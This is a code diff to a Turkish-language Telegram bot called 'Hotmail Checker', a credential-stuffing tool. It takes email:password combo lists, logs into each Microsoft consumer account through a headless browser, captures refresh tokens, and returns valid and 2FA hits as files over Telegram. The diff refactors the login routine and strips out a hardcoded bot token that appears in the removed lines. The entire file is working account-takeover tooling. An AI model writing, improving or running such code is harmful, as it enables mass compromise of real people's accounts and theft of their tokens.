@@ -7,8 +7,8 @@ import requests
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from playwright.sync_api import sync_playwright, TimeoutError as PWTimeout
 
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "8802539702:AAEZuTohart9RA5j_laukV6iCd3F8db35oc")
-ADMIN_ID = int(os.environ.get("ADMIN_ID", "7969180514"))
+BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
+ADMIN_ID = int(os.environ.get("ADMIN_ID", "0"))
 
 CLIENT_ID = "9e5f94bc-e8a4-4e73-b8be-63364c29d753"
 AUTHORITY = "https://login.microsoftonline.com/consumers"
@@ -21,8 +21,26 @@ UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
       "AppleWebKit/537.36 (KHTML, like Gecko) "
       "Chrome/120.0.0.0 Safari/537.36")
 
+CHROMIUM_ARGS = [
+    "--no-sandbox",
+    "--disable-dev-shm-usage",
+    "--disable-gpu",
+    "--single-process",
+    "--no-zygote",
+    "--disable-extensions",
+    "--disable-background-networking",
+    "--disable-sync",
+    "--disable-default-apps",
+    "--mute-audio",
+    "--no-first-run",
+    "--disable-setuid-sandbox",
+    "--disable-accelerated-2d-canvas",
+    "--disable-web-security",
+    "--js-flags=--max-old-space-size=128",
+]
+
 state = {
-    "running": False, "stop": False, "threads": 2,
+    "running": False, "stop": False, "threads": 1,
     "checked": 0, "total": 0, "valid": 0, "bad": 0,
     "twofa": 0, "errors": 0, "hits": [], "twofa_list": [],
     "msg_id": None, "chat_id": None,
@@ -62,62 +80,21 @@ def send_doc(chat_id, filename, content):
     requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendDocument",
                   data={"chat_id": chat_id}, files=files, timeout=60)
 
-def browser_login(email, password, timeout=45000):
-    with sync_playwright() as p:
-        browser = p.chromium.launch(headless=True,
-                                    args=["--no-sandbox", "--disable-dev-shm-usage"])
-        ctx = browser.new_context(user_agent=UA, locale="en-US",
-                                  viewport={"width": 1280, "height": 800})
-        page = ctx.new_page()
-        auth_url = (f"{AUTHORITY}/oauth2/v2.0/authorize"
-                    f"?client_id={CLIENT_ID}&response_type=code"
-                    f"&redirect_uri={REDIRECT}"
-                    f"&scope={SCOPE.replace(' ', '%20')}&prompt=login")
-        try:
-            page.goto(auth_url, timeout=timeout, wait_until="domcontentloaded")
-            page.wait_for_selector('input[type="email"], input[name="loginfmt"]',
-                                   timeout=timeout)
-            page.fill('input[type="email"], input[name="loginfmt"]', email)
-            page.click('input[type="submit"], button[type="submit"]')
-            page.wait_for_timeout(1500)
-            try:
-                page.wait_for_selector('input[type="password"], input[name="passwd"]',
-                                       timeout=timeout)
-            except PWTimeout:
-                body = page.content().lower()
-                if "doesn't exist" in body or "couldn't find" in body:
-                    return "bad", None
-                return "error:no_pass", None
-            page.fill('input[type="password"], input[name="passwd"]', password)
-            page.click('input[type="submit"], button[type="submit"]')
-            page.wait_for_timeout(3000)
-            url = page.url
-            body = page.content().lower()
-            if "nativeclient" in url and "code=" in url:
-                from urllib.parse import urlparse, parse_qs
-                code = parse_qs(urlparse(url).query).get("code", [None])[0]
-                if code:
-                    rt = exchange_code(code)
-                    return ("valid", rt) if rt else ("error:token", None)
-                return "error:no_code", None
-            twofa = ["verify your identity", "approve sign in", "enter code",
-                     "help us protect", "identity/confirm", "recover?mkt",
-                     "email/confirm", "proofup", "kmsi"]
-            if any(m in body for m in twofa) or "identity/confirm" in url:
-                return "2fa", None
-            bad = ["password is incorrect", "account doesn't exist",
-                   "couldn't find", "wrong password",
-                   "your account or password is incorrect"]
-            if any(m in body for m in bad):
-                return "bad", None
-            return "bad", None
-        except PWTimeout:
-            return "error:timeout", None
-        except Exception as e:
-            return f"error:{type(e).__name__}", None
-        finally:
-            ctx.close()
-            browser.close()
+def parse_combos(text):
+    out, seen = [], set()
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or line.startswith("#") or ":" not in line:
+            continue
+        email, pw = line.split(":", 1)
+        email = email.strip(); pw = pw.strip()
+        if "@" not in email or not pw:
+            continue
+        if email.lower() in seen:
+            continue
+        seen.add(email.lower())
+        out.append((email, pw))
+    return out
 
 def exchange_code(code):
     try:
@@ -153,6 +130,124 @@ def check_refresh(rt):
     except Exception:
         return "error:net", ""
 
+
+class CheckerSession:
+    """Tek tarayici acar, her hesap icin yeni context kullanir."""
+    def __init__(self):
+        self.pw = None
+        self.browser = None
+
+    def start(self):
+        self.pw = sync_playwright().start()
+        self.browser = self.pw.chromium.launch(
+            headless=True,
+            args=CHROMIUM_ARGS,
+        )
+
+    def stop(self):
+        try:
+            if self.browser:
+                self.browser.close()
+        except Exception:
+            pass
+        try:
+            if self.pw:
+                self.pw.stop()
+        except Exception:
+            pass
+
+    def login(self, email, password, timeout=45000):
+        ctx = None
+        page = None
+        try:
+            ctx = self.browser.new_context(
+                user_agent=UA, locale="en-US",
+                viewport={"width": 1280, "height": 800},
+            )
+            page = ctx.new_page()
+            page.set_default_timeout(timeout)
+
+            auth_url = (f"{AUTHORITY}/oauth2/v2.0/authorize"
+                        f"?client_id={CLIENT_ID}&response_type=code"
+                        f"&redirect_uri={REDIRECT}"
+                        f"&scope={SCOPE.replace(' ', '%20')}&prompt=login")
+
+            page.goto(auth_url, timeout=timeout, wait_until="domcontentloaded")
+
+            try:
+                page.wait_for_selector(
+                    'input[type="email"], input[name="loginfmt"]',
+                    timeout=20000,
+                )
+            except PWTimeout:
+                return "error:no_email_field", None
+
+            page.fill('input[type="email"], input[name="loginfmt"]', email)
+            page.click('input[type="submit"], button[type="submit"]')
+            page.wait_for_timeout(2000)
+
+            # Hatali email kontrolu
+            body = page.content().lower()
+            if "account doesn't exist" in body or "couldn't find" in body:
+                return "bad", None
+
+            try:
+                page.wait_for_selector(
+                    'input[type="password"], input[name="passwd"]',
+                    timeout=20000,
+                )
+            except PWTimeout:
+                body = page.content().lower()
+                if "password is incorrect" in body:
+                    return "bad", None
+                return "error:no_pass_field", None
+
+            page.fill('input[type="password"], input[name="passwd"]', password)
+            page.click('input[type="submit"], button[type="submit"]')
+            page.wait_for_timeout(3500)
+
+            url = page.url
+            body = page.content().lower()
+
+            if "nativeclient" in url and "code=" in url:
+                from urllib.parse import urlparse, parse_qs
+                code = parse_qs(urlparse(url).query).get("code", [None])[0]
+                if code:
+                    rt = exchange_code(code)
+                    return ("valid", rt) if rt else ("error:token", None)
+                return "error:no_code", None
+
+            twofa = ["verify your identity", "approve sign in", "enter code",
+                     "help us protect", "identity/confirm", "recover?mkt",
+                     "email/confirm", "proofup", "kmsi"]
+            if any(m in body for m in twofa) or "identity/confirm" in url:
+                return "2fa", None
+
+            bad = ["password is incorrect", "account doesn't exist",
+                   "couldn't find", "wrong password",
+                   "your account or password is incorrect"]
+            if any(m in body for m in bad):
+                return "bad", None
+
+            return "bad", None
+
+        except PWTimeout:
+            return "error:timeout", None
+        except Exception as e:
+            return f"error:{type(e).__name__}", None
+        finally:
+            try:
+                if page:
+                    page.close()
+            except Exception:
+                pass
+            try:
+                if ctx:
+                    ctx.close()
+            except Exception:
+                pass
+
+
 def run_scan(chat_id, accounts):
     with lock:
         state.update({
@@ -162,15 +257,26 @@ def run_scan(chat_id, accounts):
             "chat_id": chat_id,
         })
         threads = state["threads"]
+
     msg = send(chat_id, f"⚡ Tarama başladı\nToplam: {len(accounts)}\nThread: {threads}")
     with lock:
         state["msg_id"] = msg.get("result", {}).get("message_id")
+
+    session = CheckerSession()
+    try:
+        session.start()
+        send(chat_id, "🌐 Tarayıcı hazır, taranıyor...")
+    except Exception as e:
+        send(chat_id, f"❌ Tarayıcı açılamadı: {e}")
+        with lock:
+            state["running"] = False
+        return
 
     def worker(acc):
         if state["stop"]:
             return
         email, pw = acc
-        status, rt = browser_login(email, pw)
+        status, rt = session.login(email, pw)
         with lock:
             if status == "valid":
                 state["valid"] += 1
@@ -202,35 +308,26 @@ def run_scan(chat_id, accounts):
 
     pt = threading.Thread(target=progress, daemon=True)
     pt.start()
-    with ThreadPoolExecutor(max_workers=threads) as ex:
-        futs = [ex.submit(worker, a) for a in accounts]
-        for _ in as_completed(futs):
-            pass
+
+    try:
+        with ThreadPoolExecutor(max_workers=threads) as ex:
+            futs = [ex.submit(worker, a) for a in accounts]
+            for _ in as_completed(futs):
+                pass
+    finally:
+        session.stop()
+
     with lock:
         state["running"] = False
         hits = list(state["hits"]); twofa = list(state["twofa_list"])
         v = state["valid"]; b = state["bad"]; f = state["twofa"]; e = state["errors"]
+
     if hits:
         send_doc(chat_id, "hits.txt", "\n".join(hits))
     if twofa:
         send_doc(chat_id, "2fa.txt", "\n".join(twofa))
     send(chat_id, f"✅ Bitti\n\nValid: {v}\n2FA: {f}\nBad: {b}\nHata: {e}")
 
-def parse_combos(text):
-    out, seen = [], set()
-    for line in text.splitlines():
-        line = line.strip()
-        if not line or line.startswith("#") or ":" not in line:
-            continue
-        email, pw = line.split(":", 1)
-        email = email.strip(); pw = pw.strip()
-        if "@" not in email or not pw:
-            continue
-        if email.lower() in seen:
-            continue
-        seen.add(email.lower())
-        out.append((email, pw))
-    return out
 
 def main_menu(chat_id):
     with lock:
@@ -239,6 +336,7 @@ def main_menu(chat_id):
         [{"text": f"⚙️ Thread: {th}", "callback_data": "thread"}],
     ]}
     send(chat_id, f"🔍 Hotmail Checker\n\nThread: {th}\n\nCombo dosyası gönder.", kb)
+
 
 def thread_menu(chat_id):
     kb = {"inline_keyboard": [
@@ -252,8 +350,9 @@ def thread_menu(chat_id):
     ]}
     send(chat_id, "⚙️ Thread seç:", kb)
 
+
 def main():
-    if not BOT_TOKEN or BOT_TOKEN == "BURAYA_TOKEN":
+    if not BOT_TOKEN:
         print("BOT_TOKEN yok"); sys.exit(1)
     offset = 0
     print("Bot başladı")
@@ -311,6 +410,7 @@ def main():
         except Exception as e:
             print(f"[LOOP] {e}")
             time.sleep(5)
+
 
 if __name__ == "__main__":
     main()
